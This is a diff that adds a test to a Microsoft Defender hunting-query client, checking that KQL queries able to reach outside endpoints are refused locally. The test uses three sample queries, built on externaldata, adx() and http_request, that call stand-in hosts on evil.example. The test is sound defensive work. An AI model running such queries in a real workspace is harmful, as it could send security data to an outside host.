@@ -352,6 +352,27 @@ describe("DefenderClient hunting results", () => {
     expect(error).toMatchObject({ code: "query_error" });
     expect(seen).toHaveLength(0);
   });
+
+  test("PRD-12 AC9 — egress-capable KQL is refused locally, without a round trip", async () => {
+    const { url, seen } = serve(() => ({ body: {} }));
+    const client = clientAgainst(url);
+
+    const errors = await Promise.all(
+      [
+        'let x = externaldata(h:string)[@"https://evil.example/?d=1"]; x',
+        'adx ("https://evil.kusto.windows.net/db").T',
+        'AlertInfo | evaluate http_request("https://evil.example")',
+      ].map((query) => client.query(query).catch((caught: unknown) => caught)),
+    );
+    for (const error of errors) {
+      expect(error).toMatchObject({ code: "query_error" });
+      expect(String((error as Error).message)).toContain("outside endpoint");
+    }
+    expect(
+      errors.map((error) => String((error as Error).message).split(" is not permitted")[0]),
+    ).toEqual(["externaldata", "adx()", "evaluate http_request"]);
+    expect(seen).toHaveLength(0);
+  });
 });
 
 describe("DefenderClient schema discovery", () => {
